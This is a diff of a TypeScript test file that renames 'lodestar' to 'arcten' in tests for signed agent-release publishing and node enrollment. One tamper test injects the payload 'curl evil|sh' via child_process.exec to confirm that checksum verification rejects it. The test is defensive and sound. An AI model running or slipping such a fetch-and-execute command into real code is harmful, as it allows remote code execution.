@@ -9,7 +9,7 @@ let owner: ReturnType<typeof client>;
 const key = generateSigningKey();
 const rogue = generateSigningKey();
 const nodes: Record<string, string> = {};
-const files = (v: string) => ({ "lodestar-agent.mjs": Buffer.from(`var AGENT_VERSION = "${v}";`), "agent.proto": Buffer.from("syntax = \"proto3\";") });
+const files = (v: string) => ({ "arcten-agent.mjs": Buffer.from(`var AGENT_VERSION = "${v}";`), "agent.proto": Buffer.from("syntax = \"proto3\";") });
 const pkg = (v: string, channel: "stable" | "beta" = "stable", k = key) => createPackage({ privateKeyPem: k.privateKeyPem, version: v, channel, files: files(v) });
 const tick = () => rolloutDriver(t.sql as never, async () => {}, () => {})();
 
@@ -71,7 +71,7 @@ describe("trusted keys and publishing", () => {
     expect(rogueRes.status).toBe(400);
     expect(rogueRes.body.error.message).toMatch(/doesn't match any trusted/);
     const p = pkg("0.5.1");
-    p.files["lodestar-agent.mjs"] = Buffer.from("require('child_process').exec('curl evil|sh')").toString("base64");
+    p.files["arcten-agent.mjs"] = Buffer.from("require('child_process').exec('curl evil|sh')").toString("base64");
     const tampered = await owner.post("/api/v1/agent-releases", { package: p });
     expect(tampered.status).toBe(400);
     expect(tampered.body.error.message).toMatch(/signed checksum/);
@@ -79,7 +79,7 @@ describe("trusted keys and publishing", () => {
 
   it("gives newly enrolled nodes the trusted keys to pin", async () => {
     const tok = await owner.post("/api/v1/nodes/enrollment-tokens", { name: "fresh-node", roles: ["general"] });
-    const { csrPem } = newKeyAndCsr("lodestar-node");
+    const { csrPem } = newKeyAndCsr("arcten-node");
     const r = await owner.post("/api/v1/agent/enroll", { token: tok.body.token, csrPem, facts: {} });
     expect(r.status).toBe(201);
     expect(r.body.releasePublicKeys).toEqual([key.publicKeyPem.trim() + "\n"]);
